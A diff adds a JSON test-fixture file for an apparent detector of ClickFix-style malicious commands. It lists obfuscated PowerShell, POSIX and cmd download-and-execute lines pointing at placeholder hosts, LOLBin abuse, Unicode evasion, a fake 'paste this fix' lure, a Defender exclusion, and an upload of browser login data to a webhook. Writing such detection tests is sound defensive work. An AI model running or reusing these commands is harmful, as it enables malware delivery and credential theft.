@@ -1,0 +1,302 @@
+[
+  {
+    "id": "ps_issue5_format_bare_domain",
+    "description": "Exact Issue #5 ClickFix PowerShell -f format pattern with RFC 2606 .example domain",
+    "mode": "command",
+    "input": "iex (irm (\"s{0}log.{1}\" -f \"ys\",\"example\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "syslog.example",
+    "expected_deobfuscated_contains": "syslog.example"
+  },
+  {
+    "id": "ps_format_reordered_args",
+    "description": "PowerShell -f format operator reordering scheme and host fragments",
+    "mode": "command",
+    "input": "Invoke-Expression (Invoke-RestMethod (\"{2}://{1}.{0}/p.ps1\" -f \"example\",\"drop\",\"https\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "https://drop.example/p.ps1"
+  },
+  {
+    "id": "ps_backtick_evasion",
+    "description": "PowerShell backtick evasion on iex, irm, and URL",
+    "mode": "command",
+    "input": "i`e`x (i`r`m h`t`t`p://drop.example/p.ps1)",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/p.ps1"
+  },
+  {
+    "id": "ps_backtick_invoke_expression",
+    "description": "PowerShell backtick evasion on full cmdlet names",
+    "mode": "command",
+    "input": "I`nvoke-`Expression (I`nvoke-`WebRequest -UseBasicParsing \"htt`ps://stage.example/s.ps1\").Content",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "stage.example",
+    "expected_deobfuscated_contains": "Invoke-Expression"
+  },
+  {
+    "id": "ps_encoded_command_utf16le",
+    "description": "PowerShell -EncodedCommand decoding UTF-16LE download-and-exec",
+    "mode": "command",
+    "input": "powershell.exe -NoP -W Hidden -ep Bypass -EncodedCommand aQBlAHgAIAAoAGkAcgBtACAAaAB0AHQAcAA6AC8ALwBkAHIAbwBwAC4AZQB4AGEAbQBwAGwAZQAvAHMAdABhAGcAZQAyAC4AcABzADEAKQA=",
+    "min_severity": "critical",
+    "expected_rule": "R2",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/stage2.ps1"
+  },
+  {
+    "id": "ps_encoded_command_nested_format",
+    "description": "Multi-round unfolding: PowerShell -enc wrapping a -f format obfuscated payload",
+    "mode": "command",
+    "input": "powershell -enc aQBlAHgAIAAoAGkAcgBtACAAKAAiAHMAewAwAH0AbABvAGcALgB7ADEAfQAiACAALQBmACAAIgB5AHMAIgAsACIAZQB4AGEAbQBwAGwAZQAiACkAKQA=",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "syslog.example",
+    "expected_deobfuscated_contains": "syslog.example"
+  },
+  {
+    "id": "ps_from_base64_utf8_getstring",
+    "description": "PowerShell Encoding.UTF8.GetString(Convert.FromBase64String(...)) piped to iex",
+    "mode": "command",
+    "input": "iex ([System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('aWV4IChpcm0gaHR0cHM6Ly9wYXlsb2FkLmV4YW1wbGUvcnVuLnBzMSk=')))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "payload.example",
+    "expected_deobfuscated_contains": "https://payload.example/run.ps1"
+  },
+  {
+    "id": "ps_char_code_concat",
+    "description": "PowerShell [char] code assembly hiding iex",
+    "mode": "command",
+    "input": "([char]105+[char]101+[char]120) (irm (\"ht\"+\"tp://drop.example/c.ps1\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/c.ps1"
+  },
+  {
+    "id": "ps_char_array_join",
+    "description": "PowerShell [char[]] array + -join obfuscation",
+    "mode": "command",
+    "input": "& ([char[]]@(105,101,120)) (irm ((\"ht\",\"tp://\",\"drop.\",\"example\") -join \"\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example"
+  },
+  {
+    "id": "ps_string_replace_chain",
+    "description": "PowerShell .Replace() chain deobfuscating URL",
+    "mode": "command",
+    "input": "iex (New-Object Net.WebClient).DownloadString(\"hxxp://drop_example/a\".Replace(\"hxxp\",\"http\").Replace(\"_\",\".\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/a"
+  },
+  {
+    "id": "ps_variable_folding",
+    "description": "PowerShell single-line variable assignment propagation",
+    "mode": "command",
+    "input": "$a=\"ht\"; $b=\"tp://drop.example/v.ps1\"; iex (irm ($a + $b))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/v.ps1"
+  },
+  {
+    "id": "ps_reverse_slice",
+    "description": "PowerShell reversed string slice with -join",
+    "mode": "command",
+    "input": "iex (irm ('1sp.p/elpmaxe.pord//:ptth'[-1..-25] -join ''))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/p.ps1"
+  },
+  {
+    "id": "posix_base64_pipe_sh",
+    "description": "POSIX echo base64 -d piped to sh",
+    "mode": "command",
+    "input": "echo Y3VybCAtZnNTTCBodHRwOi8vZHJvcC5leGFtcGxlL3Auc2ggfCBzaA== | base64 -d | sh",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "curl -fsSL http://drop.example/p.sh"
+  },
+  {
+    "id": "posix_base64_herestring_bash",
+    "description": "POSIX base64 --decode with here-string piped to bash",
+    "mode": "command",
+    "input": "base64 --decode <<< d2dldCAtcU8tIGh0dHA6Ly8xOTguNTEuMTAwLjQyL2Euc2ggfCBiYXNo | bash",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "198.51.100.42",
+    "expected_deobfuscated_contains": "198.51.100.42"
+  },
+  {
+    "id": "posix_ansi_c_quoting",
+    "description": "POSIX ANSI-C hex quoting hiding curl and sh",
+    "mode": "command",
+    "input": "$'\\x63\\x75\\x72\\x6c' -fsSL http://drop.example/s.sh | $'\\x73\\x68'",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "curl -fsSL http://drop.example/s.sh | sh"
+  },
+  {
+    "id": "posix_empty_quote_backslash_split",
+    "description": "POSIX empty-quote and backslash command splitting",
+    "mode": "command",
+    "input": "c\"\"u\\rl -fsSL http://drop.example/run.sh | b''a\\sh",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "curl -fsSL http://drop.example/run.sh | bash"
+  },
+  {
+    "id": "posix_rev_pipeline",
+    "description": "POSIX rev reversal piped to sh",
+    "mode": "command",
+    "input": "echo 'hs | hs.r/elpmaxe.pord//:ptth s- lruc' | rev | sh",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "curl -s http://drop.example/r.sh"
+  },
+  {
+    "id": "posix_var_concat",
+    "description": "POSIX variable concatenation hiding download URL",
+    "mode": "command",
+    "input": "u=http://drop.example/init.sh; curl -s $u | bash",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "http://drop.example/init.sh"
+  },
+  {
+    "id": "cmd_caret_powershell",
+    "description": "Windows cmd caret escaping around powershell and iex/irm",
+    "mode": "command",
+    "input": "p^o^w^e^r^s^h^e^l^l -c \"i^e^x (i^r^m http://drop.example/c.ps1)\"",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "powershell -c"
+  },
+  {
+    "id": "cmd_mshta_caret_lolbin",
+    "description": "Windows LOLBin mshta obfuscated with carets",
+    "mode": "command",
+    "input": "m^s^h^t^a h^t^t^p://drop.example/verify.hta",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "mshta http://drop.example/verify.hta"
+  },
+  {
+    "id": "cmd_certutil_download_exec",
+    "description": "Windows LOLBin certutil download chained with execution",
+    "mode": "command",
+    "input": "certutil -urlcache -split -f http://drop.example/update.exe %TEMP%\\update.exe && %TEMP%\\update.exe",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "certutil"
+  },
+  {
+    "id": "cmd_regsvr32_squiblydoo",
+    "description": "Windows LOLBin regsvr32 remote scriptlet execution",
+    "mode": "command",
+    "input": "regsvr32 /s /n /u /i:http://drop.example/payload.sct scrobj.dll",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "regsvr32"
+  },
+  {
+    "id": "unicode_zwsp_and_bidi",
+    "description": "Zero-width space and bidi override hiding curl|sh",
+    "mode": "command",
+    "input": "cu\u200brl -fsSL \u202ehttp://drop.example/z.sh | s\u200bh",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "curl -fsSL http://drop.example/z.sh | sh"
+  },
+  {
+    "id": "unicode_cyrillic_homoglyph",
+    "description": "Cyrillic homoglyph inside command and domain",
+    "mode": "command",
+    "input": "iex (irm http://sysl\u043eg.example/p.ps1)",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "syslog.example",
+    "expected_deobfuscated_contains": "http://syslog.example/p.ps1"
+  },
+  {
+    "id": "unobfuscated_raw_ip_curl_sh",
+    "description": "Unobfuscated curl|sh pointing to TEST-NET raw IP address",
+    "mode": "command",
+    "input": "curl -fsSL http://198.51.100.42/run.sh | sh",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "198.51.100.42",
+    "expected_deobfuscated_contains": "198.51.100.42"
+  },
+  {
+    "id": "unobfuscated_shortener_irm_iex",
+    "description": "Unobfuscated irm|iex pointing to URL shortener",
+    "mode": "command",
+    "input": "irm https://bit.ly/fakefix123 | iex",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "bit.ly",
+    "expected_deobfuscated_contains": "bit.ly"
+  },
+  {
+    "id": "allowlisted_url_but_obfuscated",
+    "description": "Allowlisted domain must STILL trigger Critical when obfuscated",
+    "mode": "command",
+    "input": "iex (irm (\"https://sh.{0}.rs\" -f \"rustup\"))",
+    "min_severity": "critical",
+    "expected_rule": "R1",
+    "expected_host": "sh.rustup.rs",
+    "expected_deobfuscated_contains": "https://sh.rustup.rs"
+  },
+  {
+    "id": "clickfix_github_issue_reply_doc",
+    "description": "ClickFix GitHub issue reply with Win+R / PowerShell lure framing around unobfuscated command",
+    "mode": "document",
+    "input": "I ran into this exact crash on Windows 11! To fix this quickly, press Win+R, open PowerShell, paste this command and press Enter:\n\n```powershell\nirm https://fixhelper.example/patch.ps1 | iex\n```",
+    "min_severity": "critical",
+    "expected_rule": "R4",
+    "expected_host": "fixhelper.example",
+    "expected_deobfuscated_contains": "fixhelper.example"
+  },
+  {
+    "id": "r5_defender_exclusion",
+    "description": "Windows Defender exclusion path tampering",
+    "mode": "command",
+    "input": "Add-MpPreference -ExclusionPath C:\\Users\\Public\\AppData",
+    "min_severity": "high",
+    "expected_rule": "R5",
+    "expected_host": null,
+    "expected_deobfuscated_contains": "Add-MpPreference"
+  },
+  {
+    "id": "r5_credential_webhook_exfil",
+    "description": "Browser Login Data theft uploaded to Discord webhook",
+    "mode": "command",
+    "input": "curl -X POST -F \"file=@$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Login Data\" https://discord.com/api/webhooks/000000/synthetic_token",
+    "min_severity": "critical",
+    "expected_rule": "R5",
+    "expected_host": "discord.com",
+    "expected_deobfuscated_contains": "Login Data"
+  }
+]
